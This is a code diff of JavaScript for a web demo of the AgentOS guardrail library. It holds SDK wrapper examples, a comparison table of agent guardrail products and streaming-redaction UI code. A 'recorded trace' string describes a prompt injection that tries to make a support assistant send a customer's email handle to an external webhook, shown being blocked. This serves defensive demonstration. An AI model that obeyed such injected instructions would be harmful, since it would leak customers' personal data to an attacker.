-    note: 'The same guardMemoryWrite() pattern wraps Mem0, Mastra recall with readOnly drafts, LangGraph reply nodes, and ElizaOS room history.',
-  },
-  {
-    id: 'openai-sdk',
-    title: 'Wrap OpenAI chat completion streams',
-    sub: 'OpenAI Node SDK',
-    file: 'openai-stream.ts',
-    deps: 'Depends on: openai, @framers/agentos',
-    code: `import OpenAI from 'openai';
-import { createGuardPipeline } from '@framers/agentos/safety/guardrails';
-
-const openai = new OpenAI({ apiKey: process.env.OPENAI_API_KEY ?? 'YOUR_API_KEY' });
-const pipeline = createGuardPipeline();
-
-const safeInput = pipeline.guardInput(userPrompt);
-const completion = await openai.chat.completions.create({
-  model: 'gpt-4o-mini',
-  stream: true,
-  messages: [{ role: 'user', content: safeInput.text }],
-});
-
-async function* deltas() {
-  for await (const part of completion) {
-    const token = part.choices[0]?.delta?.content;
-    if (token) yield token;
-  }
-}
-
-for await (const chunk of pipeline.guardStream(deltas())) {
-  process.stdout.write(chunk);
-}`,
-    note: 'Drop-in wrapper around OpenAI chat completion streams with zero changes to your orchestration loop.',
-  },
-  {
-    id: 'anthropic-sdk',
-    title: 'Wrap Anthropic message streams',
-    sub: 'Anthropic TypeScript SDK',
-    file: 'anthropic-stream.ts',
-    deps: 'Depends on: @anthropic-ai/sdk, @framers/agentos',
-    code: `import Anthropic from '@anthropic-ai/sdk';
-import { createGuardPipeline } from '@framers/agentos/safety/guardrails';
-
-const anthropic = new Anthropic({ apiKey: process.env.ANTHROPIC_API_KEY ?? 'YOUR_API_KEY' });
-const pipeline = createGuardPipeline();
-
-const safeInput = pipeline.guardInput(userPrompt);
-const stream = anthropic.messages.stream({
-  model: 'claude-sonnet-4-5',
-  max_tokens: 1024,
-  messages: [{ role: 'user', content: safeInput.text }],
-});
-
-async function* textDeltas() {
-  for await (const event of stream) {
-    if (event.type === 'content_block_delta' && event.delta.type === 'text_delta') {
-      yield event.delta.text;
-    }
-  }
-}
-
-for await (const chunk of pipeline.guardStream(textDeltas())) {
-  process.stdout.write(chunk);
-}`,
-    note: 'Applies identical local redaction to Claude prompt inputs and streaming text deltas.',
-  },
-  {
-    id: 'agentos-memory',
-    title: 'Check a disputed claim against saved notes',
-    sub: 'Standalone TypeScript memory write check',
+    label: 'Mem0 / Mastra / LangGraph',
     file: 'memory-write-gate.ts',
     deps: 'Depends on: @framers/agentos',
-    code: `import { createGuardPipeline } from '@framers/agentos/safety/guardrails';
+    code: `import { readFileSync } from 'node:fs';
+import { createGuardPipeline } from '@framers/agentos/safety/guardrails';
 
-const pipeline = createGuardPipeline({
+const guards = createGuardPipeline({
+  policy: readFileSync('./GUARDS.md', 'utf8'),
   premise: { provider: 'openai', model: 'gpt-4o-mini' },
 });
 
-export async function handleTurn(userMessage: string, retrievedNotes: string[]) {
-  const safeInput = pipeline.guardInput(userMessage);
-  const safeNotes = retrievedNotes.map((note) => pipeline.guardInput(note).text);
-
-  const checked = await pipeline.guardMemoryWrite({
-    userMessage: safeInput.text,
-    record: safeNotes,
-    generateDraft: () => callYourAssistant(safeInput.text, safeNotes),
+export async function guardedTurn(userMessage: string, history: Array<{ role: 'user' | 'assistant'; content: string }>) {
+  const checked = await guards.guardMemoryWrite({
+    userMessage,
+    history,
+    generateDraft: async (msg) => generateReplyWithYourFramework(msg),
   });
 
   if (checked.allowMemoryWrite && checked.messagesToPersist.length > 0) {
@@ -602,12 +419,11 @@ export async function handleTurn(userMessage: string, retrievedNotes: string[]) 
   }
   return checked.reply;
 }`,
-    note: 'Scrubs secrets locally before any model call, verifies disputed claims about past agreements against retrieved notes, and blocks unverified claims from persisting.',
+    note: 'Scrubs secrets locally before verification, checks disputed claims against retrieved history, and keeps unverified claims out of long-term memory.',
   },
   {
     id: 'agentos-gmi',
-    title: 'All five boundaries in one stateful agent',
-    sub: 'AgentOS gmi() reference runtime',
+    label: 'AgentOS GMI',
     file: 'agentos-gmi-guards.ts',
     deps: 'Depends on: @framers/agentos',
     code: `import { createPiiGuard, gmi } from '@framers/agentos';
@@ -620,14 +436,135 @@ const piiService = createPiiGuard({
 const assistant = gmi({
   provider: 'openai',
   model: 'gpt-4o-mini',
-  memory: {
-    embedding: { provider: 'openai', model: 'text-embedding-3-small' },
-  },
+  memory: { embedding: { provider: 'openai', model: 'text-embedding-3-small' } },
 });
 
 const session = assistant.session(sessionId, { userId });
 const reply = await session.send(userMessage, { guards: { services: [piiService] } });`,
-    note: 'Native cognitive-memory gmi() sessions attach false-premise checking automatically and accept createPiiGuard().asGuardrailService() for input and output scrubbing.',
+    note: 'Reference cognitive-memory runtime combining native false-premise verification with streaming PII and secret redaction.',
+  },
+];
+
+const IMPLEMENTATIONS = [
+  {
+    name: 'AgentOS',
+    href: 'https://docs.agentos.sh/guards',
+    meta: 'TypeScript · Apache-2.0',
+    input: 'Blocks or redacts',
+    toolCall: 'Blocks denied paths and secrets; allowlisted tool-key vault restore',
+    toolOutput: 'Escapes forged handles and redacts',
+    stream: 'Bounded 256-char sliding holdback',
+    memory: 'Checks disputed claims, then redacts',
+  },
+  {
+    name: 'AWS Bedrock Guardrails',
+    href: 'https://docs.aws.amazon.com/bedrock/latest/userguide/guardrails-streaming.html',
+    meta: 'Managed AWS API',
+    input: 'Blocks or masks',
+    toolCall: 'Manual ApplyGuardrail call',
+    toolOutput: 'Manual ApplyGuardrail call',
+    stream: 'Sync buffers before emit; async emits before check',
+    memory: 'Grounding check only',
+  },
+  {
+    name: 'Claude Code (by hook)',
+    href: 'https://code.claude.com/docs/en/hooks',
+    meta: 'Lifecycle hooks',
+    input: 'Blocks (UserPromptSubmit)',
+    toolCall: 'Blocks or rewrites (PreToolUse)',
+    toolOutput: 'Rewrites (PostToolUse)',
+    stream: 'Terminal display only',
+    memory: 'By hook on file or MCP memory writes',
+  },
+  {
+    name: 'Cloudflare AI Gateway DLP',
+    href: 'https://developers.cloudflare.com/ai-gateway/features/dlp/',
+    meta: 'Edge HTTP proxy',
+    input: 'Blocks or logs',
+    toolCall: 'Blocks on routed requests',
+    toolOutput: 'Blocks on routed responses',
+    stream: 'Buffers full reply before checking',
+    memory: 'HTTP proxy layer only',
+  },
+  {
+    name: 'Codex (by hook)',
+    href: 'https://learn.chatgpt.com/docs/hooks',
+    meta: 'Lifecycle hooks',
+    input: 'Blocks (UserPromptSubmit)',
+    toolCall: 'Blocks or rewrites (PreToolUse)',
+    toolOutput: 'Replaces output message (PostToolUse)',
+    stream: 'None built in',
+    memory: 'Custom hooks only',
+  },
+  {
+    name: 'Grok Build (by hook)',
+    href: 'https://docs.grok.com/build/agents-window/hooks',
+    meta: 'Lifecycle hooks',
+    input: 'Blocks (beforeSubmitPrompt)',
+    toolCall: 'Blocks or rewrites (beforeShell / ReadFile / MCP)',
+    toolOutput: 'MCP tool results (afterMCPExecution)',
+    stream: 'None built in',
+    memory: 'None built in',
+  },
+  {
+    name: 'guards_md.py (Python stdlib)',
+    href: 'https://github.com/framerslab/agentos/tree/master/packages/guards-md-py',
+    meta: 'Python 3.9+ · Apache-2.0',
+    input: 'Redacts locally',
+    toolCall: 'Checks deny_paths globs',
+    toolOutput: 'Redacts locally',
+    stream: 'Bounded 256-char sliding holdback',
+    memory: 'Redacts before persistence',
+  },
+  {
+    name: 'LangChain / LangGraph',
+    href: 'https://docs.langchain.com/oss/python/langchain/guardrails',
+    meta: 'Python / TypeScript · MIT',
+    input: 'Blocks or redacts (PIIMiddleware)',
+    toolCall: 'Blocks or redacts (wrap_tool_call)',
+    toolOutput: 'Redacts post-step',
+    stream: 'Post-generation check',
+    memory: 'Custom graph node only',
+  },
+  {
+    name: 'LlamaFirewall',
+    href: 'https://meta-llama.github.io/PurpleLlama/LlamaFirewall/',
+    meta: 'Python · MIT',
+    input: 'Blocks (PromptGuard 2 / regex)',
+    toolCall: 'Blocks (AlignmentCheck / CodeShield)',
+    toolOutput: 'Scans tool results',
+    stream: 'Turn and trace scanning',
+    memory: 'None built in',
+  },
+  {
+    name: 'Mastra Processors',
+    href: 'https://mastra.ai/docs/agents/processors',
+    meta: 'TypeScript · Apache-2.0',
+    input: 'Blocks or redacts (PIIDetector)',
+    toolCall: 'Custom tool wrapper',
+    toolOutput: 'Custom tool wrapper',
+    stream: 'Output stream processor hook',
+    memory: 'Read-only flag; pair with guardMemoryWrite',
+  },
+  {
+    name: 'NeMo Guardrails',
+    href: 'https://docs.nvidia.com/nemo/guardrails/configure-guardrails/yaml-schema/streaming/output-rail-streaming',
+    meta: 'Python · Apache-2.0',
+    input: 'Blocks or rewrites (input rails)',
+    toolCall: 'Blocks (execution rails)',
+    toolOutput: 'Blocks or rewrites (retrieval rails)',
+    stream: 'Chunked output rails',
+    memory: 'None built in',
+  },
+  {
+    name: 'OpenAI Agents SDK',
+    href: 'https://openai.github.io/openai-agents-python/guardrails/',
+    meta: 'Python / TypeScript · MIT',
+    input: 'Blocks via tripwire (InputGuardrail)',
+    toolCall: 'Blocks (ToolInputGuardrail)',
+    toolOutput: 'Blocks (ToolOutputGuardrail)',
+    stream: 'Runs on completed output',
+    memory: 'None built in',
   },
 ];
 
@@ -656,7 +593,6 @@ function renderNaiveLineWithLeaks(line, leakedSecrets) {
     return `<mark class="redact-bar">${escapeHtml(label)}</mark>`;
   });
 
-  // Highlight any surviving substring (>= 8 contiguous chars of a leaked secret)
   for (const sec of leakedSecrets) {
     if (!sec) continue;
     let bestSub = '';
@@ -687,19 +623,22 @@ function renderNaiveLineWithLeaks(line, leakedSecrets) {
 
 function initTheme() {
   const btn = document.getElementById('theme-toggle');
+  const label = document.getElementById('theme-label');
   if (!btn) return;
   const root = document.documentElement;
-  const mql = window.matchMedia('(prefers-color-scheme: dark)');
+  const mql = window.matchMedia('(prefers-color-scheme: light)');
 
-  const effectiveDark = () => {
+  const effectiveLight = () => {
     const explicit = root.getAttribute('data-theme');
-    if (explicit === 'dark') return true;
-    if (explicit === 'light') return false;
+    if (explicit === 'light') return true;
+    if (explicit === 'dark') return false;
     return mql.matches;
   };
 
   const syncLabel = () => {
-    btn.textContent = effectiveDark() ? 'Light' : 'Dark';
+    const nextLabel = effectiveLight() ? 'Dark' : 'Light';
+    if (label) label.textContent = nextLabel;
+    btn.setAttribute('aria-label', `Switch to ${nextLabel.toLowerCase()} theme`);
   };
 
   try {
@@ -712,19 +651,19 @@ function initTheme() {
 
   mql.addEventListener('change', syncLabel);
   btn.addEventListener('click', () => {
-    const next = effectiveDark() ? 'light' : 'dark';
+    const next = effectiveLight() ? 'dark' : 'light';
     root.setAttribute('data-theme', next);
     try { localStorage.setItem('guards-md-theme', next); } catch {}
     syncLabel();
   });
 }
 
-function initNavCarousel() {
-  const shell = document.querySelector('[data-nav-carousel]');
+function initHorizontalCarousel(shellSel, trackSel, prevSel, nextSel) {
+  const shell = document.querySelector(shellSel);
   if (!shell) return;
-  const track = shell.querySelector('[data-nav-track]');
-  const prev = shell.querySelector('[data-nav-prev]');
-  const next = shell.querySelector('[data-nav-next]');
+  const track = shell.querySelector(trackSel);
+  const prev = shell.querySelector(prevSel);
+  const next = shell.querySelector(nextSel);
   if (!track || !prev || !next) return;
 
   const update = () => {
@@ -734,35 +673,147 @@ function initNavCarousel() {
     prev.disabled = track.scrollLeft <= 2;
     next.disabled = track.scrollWidth - track.clientWidth - track.scrollLeft <= 2;
   };
-  prev.addEventListener('click', () => track.scrollBy({ left: -180, behavior: 'smooth' }));
-  next.addEventListener('click', () => track.scrollBy({ left: 180, behavior: 'smooth' }));
+  prev.addEventListener('click', () => track.scrollBy({ left: -200, behavior: 'smooth' }));
+  next.addEventListener('click', () => track.scrollBy({ left: 200, behavior: 'smooth' }));
   track.addEventListener('keydown', (ev) => {
     if (ev.key === 'ArrowLeft') {
       ev.preventDefault();
-      track.scrollBy({ left: -140, behavior: 'smooth' });
+      track.scrollBy({ left: -160, behavior: 'smooth' });
     } else if (ev.key === 'ArrowRight') {
       ev.preventDefault();
-      track.scrollBy({ left: 140, behavior: 'smooth' });
+      track.scrollBy({ left: 160, behavior: 'smooth' });
     }
   });
   track.addEventListener('scroll', update, { passive: true });
   window.addEventListener('resize', update);
-  update();
+  window.requestAnimationFrame(update);
+  return update;
 }
 
-function initHeroCopy() {
-  const btn = document.getElementById('copy-hero-file');
-  if (!btn) return;
-  btn.addEventListener('click', async () => {
-    try {
-      await navigator.clipboard.writeText(HERO_GUARDS_MD);
-      btn.textContent = 'Copied';
-      window.setTimeout(() => { btn.textContent = 'Copy the file'; }, 1800);
-    } catch {
-      btn.textContent = 'Copy failed';
-      window.setTimeout(() => { btn.textContent = 'Copy the file'; }, 2200);
+function initHeroStage() {
+  const railEl = document.getElementById('hero-loop-rail');
+  const pipelinePanel = document.getElementById('stage-panel-pipeline');
+  const stripEl = document.getElementById('stage-code-strip');
+  const stripTitle = document.getElementById('strip-code-title');
+  const stripBody = document.getElementById('strip-code-body');
+  const codePanel = document.getElementById('stage-panel-code');
+  const codeMeta = document.getElementById('stage-code-meta');
+  const codePre = document.getElementById('stage-code-pre');
+  const copyBtn = document.getElementById('copy-stage-code');
+  const tabs = Array.from(document.querySelectorAll('.stage-tab[data-stage-tab]'));
+  if (!railEl || !pipelinePanel || !codePanel) return;
+
+  let activeTab = 'pipeline';
+  let activeStep = 4; // Start on Step 4 (guardStream 256-char sliding holdback gate)
+
+  const renderNode = (g) => {
+    const expanded = g.step === activeStep;
+    const badgeClass = g.tone === 'block' ? 'loop-badge-block' : 'loop-badge-redact';
+    const afterText = g.run(g.raw);
+    const rulerHtml = g.hasRuler
+      ? `<div class="gate-ruler-wrap" aria-label="256-character sliding holdback window">
+          <div class="gate-ruler-track">
+            <span class="stream-chip">...</span>
+            <span class="stream-window-bracket"><span>sk-pro</span><span>|</span><span>j-9A8b...</span></span>
+            <span class="stream-chip">done.</span>
+          </div>
+          <div class="gate-ruler-ticks" aria-hidden="true"></div>
+        </div>`
+      : '';
+
+    return `
+      <button type="button" class="loop-node" data-gate-step="${g.step}" aria-expanded="${expanded}">
+        <div class="loop-node-head">
+          <span class="loop-step-dot">${g.step}</span>
+          <span class="loop-node-meta">
+            <span class="loop-fn">${escapeHtml(g.fn)}</span>
+            <span class="loop-where">${escapeHtml(g.where)}</span>
+          </span>
+          <span class="loop-badge ${badgeClass}">${escapeHtml(g.badge)}</span>
+        </div>
+        <div class="gate-detail"${expanded ? '' : ' hidden'}>
+          ${rulerHtml}
+          <div class="gate-io-grid">
+            <div class="gate-io-box"><span class="gate-io-label">Intercepted payload</span>${escapeHtml(g.raw)}</div>
+            <div class="gate-io-box"><span class="gate-io-label">Enforced output</span>${renderWithInkBars(afterText)}</div>
+          </div>
+          <p class="gate-summary">${escapeHtml(g.summary)}</p>
+        </div>
+      </button>
+    `;
+  };
+
+  const renderRail = () => {
+    const [g1, g2, g3, g4, g5] = HERO_LOOP_GATES;
+    railEl.innerHTML = `
+      ${renderNode(g1)}
+      <div class="loop-cycle-group">
+        <div class="loop-return-arc" aria-hidden="true"></div>
+        <div class="loop-model-pill" aria-label="Model call inside agent loop">
+          <span><strong>Model turn</strong> (OpenAI, Anthropic, local)</span>
+          <span>loops with tool output</span>
+        </div>
+        ${renderNode(g2)}
+        ${renderNode(g3)}
+      </div>
+      ${renderNode(g4)}
+      ${renderNode(g5)}
+    `;
+
+    const activeGate = HERO_LOOP_GATES.find((g) => g.step === activeStep) || HERO_LOOP_GATES[3];
+    if (stripTitle) stripTitle.textContent = activeGate.stripTitle;
+    if (stripBody) stripBody.textContent = activeGate.stripCode;
+
+    railEl.querySelectorAll('.loop-node[data-gate-step]').forEach((btn) => {
+      btn.addEventListener('click', () => {
+        activeStep = Number(btn.dataset.gateStep);
+        renderRail();
+      });
+    });
+  };
+
+  const renderTab = () => {
+    tabs.forEach((b) => b.setAttribute('aria-selected', String(b.dataset.stageTab === activeTab)));
+    if (activeTab === 'pipeline') {
+      pipelinePanel.hidden = false;
+      if (stripEl) stripEl.hidden = false;
+      codePanel.hidden = true;
+      renderRail();
+    } else {
+      pipelinePanel.hidden = true;
+      if (stripEl) stripEl.hidden = true;
+      codePanel.hidden = false;
+      const spec = HERO_STAGE_TABS[activeTab];
+      if (spec) {
+        codeMeta.textContent = spec.meta;
+        codePre.textContent = spec.code;
+      }
     }
+  };
+
+  tabs.forEach((btn) => {
+    btn.addEventListener('click', () => {
+      activeTab = btn.dataset.stageTab;
+      renderTab();
+    });
   });
+
+  if (copyBtn) {
+    copyBtn.addEventListener('click', async () => {
+      const spec = HERO_STAGE_TABS[activeTab];
+      if (!spec) return;
+      try {
+        await navigator.clipboard.writeText(spec.code);
+        copyBtn.textContent = 'Copied';
+        window.setTimeout(() => { copyBtn.textContent = 'Copy'; }, 1800);
+      } catch {
+        copyBtn.textContent = 'Copy failed';
+        window.setTimeout(() => { copyBtn.textContent = 'Copy'; }, 1800);
+      }
+    });
+  }
+
+  renderTab();
 }
 
 function initLiveTool() {
@@ -774,6 +825,7 @@ function initLiveTool() {
   const preset = buildDemoPresets()[0];
   let activeScenario = 'diff';
   let chunkMode = '16-char';
+  let mobilePane = 'guarded';
   let sampleText = preset.sampleInput;
   let policyText = EDITABLE_DEFAULT_POLICY;
   let activePolicy = {
@@ -811,46 +863,37 @@ function initLiveTool() {
 
   function renderRecordedTrace(kind) {
     if (kind === 'vault') {
-      scenarioNote.innerHTML = '<span class="recorded-label">Recorded trace:</span> A support assistant needs a customer email to run a billing lookup while an untrusted note attempts to post the handle to an external webhook.';
+      scenarioNote.innerHTML = '<span class="recorded-label">Recorded trace:</span> A support assistant looks up a customer email in an allowlisted billing tool while a prompt injection tries to exfiltrate the handle to a webhook.';
       traceView.innerHTML = `
         <div class="trace-step">
           <div class="trace-step-label">1. Inbound message scrubbed before model call</div>
-          <pre class="trace-code">Customer Maya Chen (<mark class="redact-bar">EMAIL_a7f2_1</mark>, phone <mark class="redact-bar">PHONE_a7f2_1</mark>) opened ticket #8841.\nStripe log snippet: <mark class="redact-bar">STRIPE_KEY</mark> (secrets are never vaulted)</pre>
+          <pre class="trace-code">Customer Maya Chen (<mark class="redact-bar">EMAIL_a7f2_1</mark>, phone <mark class="redact-bar">PHONE_a7f2_1</mark>) opened ticket #8841.\nStripe snippet: <mark class="redact-bar">STRIPE_KEY</mark> (secrets are never vaulted)</pre>
         </div>
         <div class="trace-step">
           <div class="trace-step-label">2. Allowlisted tool call: <code>billing.lookupCustomer</code> (argument <code>email</code>)</div>
-          <pre class="trace-code">Outcome: RESTORED (vault handle resolved to real address inside local tool handler only)</pre>
+          <pre class="trace-code">Outcome: RESTORED inside local billing tool handler only</pre>
         </div>
         <div class="trace-step">
-          <div class="trace-step-label">3. Unlisted tool call from prompt injection: <code>http.postWebhook</code> (argument <code>body</code>)</div>
-          <pre class="trace-code">Outcome: <mark class="leak-mark">VAULT_TOOL_UNAUTHORIZED</mark> (blocked before HTTP request; handle never restored)</pre>
+          <div class="trace-step-label">3. Unlisted tool call from prompt injection: <code>http.postWebhook</code></div>
+          <pre class="trace-code">Outcome: <mark class="leak-mark">VAULT_TOOL_UNAUTHORIZED</mark> (blocked before HTTP request)</pre>
         </div>
       `;
     } else {
-      scenarioNote.innerHTML = '<span class="recorded-label">Recorded trace:</span> Session 1 agreed on a 120 req/min webhook cap. In session 2, the user claims 1,000 req/min was approved and pastes an API key.';
+      scenarioNote.innerHTML = '<span class="recorded-label">Recorded trace:</span> Session 1 agreed on a 120 req/min webhook cap. In Session 2, the user claims 1,000 req/min was approved and pastes an API key.';
       traceView.innerHTML = `
         <div class="trace-step">
           <div class="trace-step-label">1. Session 1 saved record</div>
-          <pre class="trace-code">"Let us cap each workspace at 120 webhook requests per minute with a burst of 20."</pre>
+          <pre class="trace-code">"Cap each workspace at 120 webhook requests per minute with a burst of 20."</pre>
         </div>
         <div class="trace-step">
-          <div class="trace-step-label">2. Session 2 user message (credential scrubbed locally before verification)</div>
-          <pre class="trace-code">"Last session you already approved raising our webhook limit to 1,000 req/min. Token: <mark class="redact-bar">OPENAI_KEY</mark>"</pre>
+          <div class="trace-step-label">2. Session 2 message (credential scrubbed locally before verification)</div>
+          <pre class="trace-code">"Last session you approved raising our limit to 1,000 req/min. Token: <mark class="redact-bar">OPENAI_KEY</mark>"</pre>
         </div>
         <div class="trace-step">
-          <div class="trace-step-label">3. Memory write boundary outcome</div>
-          <pre class="trace-code">priorClaimCueMatched = true ("you already approved")\ncontradictsRecord    = true (record specifies 120 req/min, not 1,000)\nallowMemoryWrite     = false (<mark class="leak-mark">not saved</mark>; assistant cites the 120 req/min decision)</pre>
+          <div class="trace-step-label">3. Memory write gate result</div>
+          <pre class="trace-code">priorClaimCueMatched = true\ncontradictsRecord    = true (record holds 120 req/min)\nallowMemoryWrite     = false (<mark class="leak-mark">write blocked</mark>)</pre>
         </div>
       `;
-    }
-  }
-
-  function scrollDiffToEnd() {
-    diffRows.scrollTop = diffRows.scrollHeight;
-    if (diffMobilePanes) {
-      diffMobilePanes.querySelectorAll('.diff-pane-rows').forEach((el) => {
-        el.scrollTop = el.scrollHeight;
-      });
     }
   }
 
@@ -903,52 +946,55 @@ function initLiveTool() {
       mobileGuardedRows += `<div class="diff-single-row"><span class="diff-ln">${i + 1}</span><span class="diff-code">${gHtml || '&nbsp;'}</span></div>`;
     }
     diffRows.innerHTML = rowsHtml;
+
     if (diffMobilePanes) {
       diffMobilePanes.innerHTML = `
-        <div class="diff-pane">
-          <div class="diff-pane-head">Regex on each chunk</div>
-          <div class="diff-pane-rows" data-pane="naive">${mobileNaiveRows}</div>
+        <div class="diff-mobile-switch" role="tablist" aria-label="Choose mobile diff pane">
+          <button type="button" class="tab-btn" role="tab" data-mobile-pane="guarded" aria-selected="${mobilePane === 'guarded'}">${escapeHtml(holdbackTitle)}</button>
+          <button type="button" class="tab-btn" role="tab" data-mobile-pane="naive" aria-selected="${mobilePane === 'naive'}">Per-chunk regex</button>
         </div>
-        <div class="diff-pane">
-          <div class="diff-pane-head">${escapeHtml(holdbackTitle)}</div>
-          <div class="diff-pane-rows" data-pane="guarded">${mobileGuardedRows}</div>
-        </div>
+        <div class="diff-pane-rows">${mobilePane === 'guarded' ? mobileGuardedRows : mobileNaiveRows}</div>
       `;
+      diffMobilePanes.querySelectorAll('[data-mobile-pane]').forEach((b) => {
+        b.addEventListener('click', () => {
+          mobilePane = b.dataset.mobilePane;
+          renderDiff();
+        });
+      });
     }
+
     if (!isEdited) {
-      scrollDiffToEnd();
+      diffRows.scrollTop = diffRows.scrollHeight;
     }
 
     const totalTargets = res.effectiveCheckTotal;
     const codeTotal = isEdited ? 0 : preset.preservedDiffSubstrings.length;
-    const codeColText = isEdited
-      ? 'Not scored on edited text'
-      : `${res.diffFalsePositives} of ${codeTotal}`;
+    const codeColText = isEdited ? 'Not scored on custom input' : `${res.diffFalsePositives} of ${codeTotal}`;
     const naiveCodeFp = isEdited
-      ? 'Not scored on edited text'
+      ? 'Not scored on custom input'
       : `${preset.preservedDiffSubstrings.filter((s) => !res.naiveOutput.includes(s)).length} of ${codeTotal}`;
     const fullCodeFp = isEdited
-      ? 'Not scored on edited text'
+      ? 'Not scored on custom input'
       : `${preset.preservedDiffSubstrings.filter((s) => !res.singlePassOutput.includes(s)).length} of ${codeTotal}`;
 
     summaryBody.innerHTML = `
       <tr>
         <td>Regex on each chunk</td>
-        <td class="${res.naiveLeakCount > 0 ? 'leak-num' : ''}">${res.naiveLeakCount} of ${totalTargets}</td>
+        <td class="${res.naiveLeakCount > 0 ? 'leak-num' : 'safe-num'}">${res.naiveLeakCount} of ${totalTargets}</td>
         <td>${naiveCodeFp}</td>
         <td>${res.naiveFirstEmitChar.toLocaleString()} characters</td>
       </tr>
       <tr>
         <td>${escapeHtml(holdbackTitle)}</td>
-        <td class="${res.guardedLeakCount > 0 ? 'leak-num' : ''}">${res.guardedLeakCount} of ${totalTargets}</td>
+        <td class="${res.guardedLeakCount > 0 ? 'leak-num' : 'safe-num'}">${res.guardedLeakCount} of ${totalTargets}</td>
         <td>${codeColText}</td>
         <td>${res.guardedFirstEmitChar.toLocaleString()} characters</td>
       </tr>
       <tr>
-        <td>Wait for the full reply</td>
-        <td class="${res.singlePassLeakCount > 0 ? 'leak-num' : ''}">${res.singlePassLeakCount} of ${totalTargets}</td>
+        <td>Wait for full reply (batch)</td>
+        <td class="${res.singlePassLeakCount > 0 ? 'leak-num' : 'safe-num'}">${res.singlePassLeakCount} of ${totalTargets}</td>
         <td>${fullCodeFp}</td>
-        <td>${sampleText.length.toLocaleString()} characters</td>
+        <td>${sampleText.length.toLocaleString()} characters (100%)</td>
       </tr>
     `;
 
@@ -975,7 +1021,7 @@ function initLiveTool() {
   cutBtn.addEventListener('click', () => {
     if (hasPolicyError) return;
     const check = runRandomCutEquivalence(sampleText, 200, activePolicy);
-    cutResult.textContent = `${check.passed} of ${check.total} random splits matched a single pass (${check.elapsedMs} ms).`;
+    cutResult.textContent = `${check.passed} of ${check.total} random splits matched a full-text single pass (${check.elapsedMs} ms).`;
   });
 
   editorBtn.addEventListener('click', () => {
@@ -1001,7 +1047,7 @@ function initLiveTool() {
     const parsed = parseEditableGuardsPolicy(policyText);
     if (!parsed.ok) {
       hasPolicyError = true;
-      const msg = `Policy error (showing last valid policy): ${parsed.error}`;
+      const msg = `Policy error (holding last valid policy): ${parsed.error}`;
       policyError.textContent = msg;
       policyError.hidden = false;
       if (staleBanner) {
@@ -1042,14 +1088,99 @@ function initLiveTool() {
     renderDiff();
   });
 
-  const mobileMq = window.matchMedia('(max-width: 960px)');
-  mobileMq.addEventListener('change', () => {
-    if (activeScenario === 'diff' && sampleText === preset.sampleInput) {
-      window.requestAnimationFrame(scrollDiffToEnd);
-    }
-  });
-
   renderDiff();
+}
+
+function initStacks() {
+  const listEl = document.getElementById('example-list');
+  const panelEl = document.getElementById('example-panel');
+  const fileEl = document.getElementById('example-file');
+  const depsEl = document.getElementById('example-deps');
+  const codeEl = document.getElementById('example-code');
+  const noteEl = document.getElementById('example-note');
+  const copyBtn = document.getElementById('copy-example-btn');
+  if (!listEl || !fileEl || !codeEl) return;
+
+  let activeId = STACK_EXAMPLES[0].id;
+  const rawHash = window.location.hash.replace(/^#/, '');
+  const hashParams = new URLSearchParams(rawHash);
+  const exParam = hashParams.get('example') || hashParams.get('stack');
+  if (exParam && STACK_EXAMPLES.some((e) => e.id === exParam)) {
+    activeId = exParam;
+  }
+
+  const updateCarousel = initHorizontalCarousel('[data-stack-carousel]', '#example-list', '[data-stack-prev]', '[data-stack-next]');
+
+  const render = (focusActive = false) => {
+    const active = STACK_EXAMPLES.find((e) => e.id === activeId) || STACK_EXAMPLES[0];
+    listEl.innerHTML = STACK_EXAMPLES.map((ex) => {
+      const sel = ex.id === active.id;
+      return `<button type="button" id="stack-tab-${ex.id}" class="stack-pill" role="tab" data-ex="${ex.id}" aria-selected="${sel}" aria-controls="example-panel" tabindex="${sel ? '0' : '-1'}">${escapeHtml(ex.label)}</button>`;
+    }).join('');
+
+    if (panelEl) panelEl.setAttribute('aria-labelledby', `stack-tab-${active.id}`);
+
+    const items = Array.from(listEl.querySelectorAll('.stack-pill'));
+    items.forEach((btn, idx) => {
+      btn.addEventListener('click', () => {
+        activeId = btn.dataset.ex;
+        render(false);
+      });
+      btn.addEventListener('keydown', (ev) => {
+        let nextIdx = -1;
+        if (ev.key === 'ArrowRight') nextIdx = (idx + 1) % items.length;
+        else if (ev.key === 'ArrowLeft') nextIdx = (idx - 1 + items.length) % items.length;
+        if (nextIdx !== -1) {
+          ev.preventDefault();
+          activeId = STACK_EXAMPLES[nextIdx].id;
+          render(true);
+        }
+      });
+    });
+
+    if (focusActive) {
+      const target = document.getElementById(`stack-tab-${active.id}`);
+      if (target) target.focus();
+    }
+
+    fileEl.textContent = active.file;
+    depsEl.textContent = active.deps;
+    codeEl.textContent = active.code;
+    noteEl.textContent = active.note;
+    if (updateCarousel) window.requestAnimationFrame(updateCarousel);
+  };
+
+  if (copyBtn) {
+    copyBtn.addEventListener('click', async () => {
+      const active = STACK_EXAMPLES.find((e) => e.id === activeId) || STACK_EXAMPLES[0];
+      try {
+        await navigator.clipboard.writeText(active.code);
+        copyBtn.textContent = 'Copied';
+        window.setTimeout(() => { copyBtn.textContent = 'Copy'; }, 1800);
+      } catch {
+        copyBtn.textContent = 'Copy failed';
+        window.setTimeout(() => { copyBtn.textContent = 'Copy'; }, 1800);
+      }
+    });
+  }
+
+  render(false);
+}
+
+function initExplorerTabs() {
+  const tabs = Array.from(document.querySelectorAll('[data-explorer-tab]'));
+  const implPanel = document.getElementById('explorer-panel-impl');
+  const patPanel = document.getElementById('explorer-panel-patterns');
+  if (!tabs.length || !implPanel || !patPanel) return;
+
+  tabs.forEach((btn) => {
+    btn.addEventListener('click', () => {
+      const target = btn.dataset.explorerTab;
+      tabs.forEach((b) => b.setAttribute('aria-selected', String(b === btn)));
+      implPanel.hidden = target !== 'impl';
+      patPanel.hidden = target !== 'patterns';
+    });
+  });
 }
 
 function initCategories() {
@@ -1066,7 +1197,7 @@ function initCategories() {
     const items = TIER0_CATEGORIES.filter((c) => c.group === g.key);
     const rows = items.map((c) => `
       <tr>
-        <td>${escapeHtml(c.id)}</td>
+        <td><code>${escapeHtml(c.id)}</code></td>
         <td>${escapeHtml(c.validation)}</td>
         <td>${c.vaultable ? 'Vault optional' : 'One-way redact'}</td>
       </tr>
@@ -1161,109 +1292,367 @@ function initImplementations() {
   render();
 }
 
-function initExamples() {
-  const listEl = document.getElementById('example-list');
-  const panelEl = document.getElementById('example-panel');
-  const fileEl = document.getElementById('example-file');
-  const depsEl = document.getElementById('example-deps');
-  const codeEl = document.getElementById('example-code');
-  const noteEl = document.getElementById('example-note');
-  const copyBtn = document.getElementById('copy-example-btn');
